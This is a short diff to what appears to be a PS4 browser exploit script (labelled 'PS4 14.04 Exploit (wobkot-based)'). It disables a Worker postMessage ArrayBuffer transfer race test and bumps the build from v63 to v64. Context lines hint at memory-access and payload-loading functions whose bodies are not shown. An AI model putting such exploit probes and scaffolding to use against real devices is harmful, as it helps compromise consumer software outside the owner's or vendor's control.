@@ -625,30 +625,8 @@ var arw = {
       } catch(e) { logger.info('test6 err: ' + e.message); }
     })();
 
-    // === Test 7: Worker + postMessage transfer race ===
-    logger.info('=== Test 7: Worker race ===');
-    (function() {
-      try {
-        var blob = new Blob(['onmessage=function(e){var ab=e.data;postMessage(ab.byteLength,[ab]);}'], {type:'text/javascript'});
-        var url = URL.createObjectURL(blob);
-        var w = new Worker(url);
-        var testAB = new ArrayBuffer(400);
-        var testView = new Uint8Array(testAB);
-        for (var i = 0; i < 400; i++) testView[i] = 0xDD;
-
-        w.onmessage = function(e) {
-          logger.info('worker replied: ' + e.data);
-          logger.info('post-worker: ab.byteLength=' + testAB.byteLength);
-          logger.info('post-worker: view.len=' + testView.length + ' [0]=' + testView[0]);
-          w.terminate();
-        };
-        w.onerror = function(e) {
-          logger.info('worker err: ' + e.message);
-        };
-        w.postMessage(testAB, [testAB]);
-        logger.info('worker: sent AB, main ab.byteLength=' + testAB.byteLength);
-      } catch(e) { logger.info('test7 err: ' + e.message); }
-    })();
+    // === Test 7: Worker (DISABLED - may crash PS4 browser) ===
+    logger.info('=== Test 7: Worker SKIPPED (crash risk) ===');
 
     // === Test 8: structuredClone with Proxy ===
     logger.info('=== Test 8: structuredClone+Proxy ===');
@@ -736,7 +714,7 @@ var arw = {
     })();
 
     // Allow async tests to complete
-      throw new Error('v63 proxy/species/worker test complete');
+      throw new Error('v64 proxy/species test complete');
     }, 3000);
   },
   view: function(addr) {
@@ -1758,7 +1736,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v63 ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v64 ===');
 
   try {
     version.init();
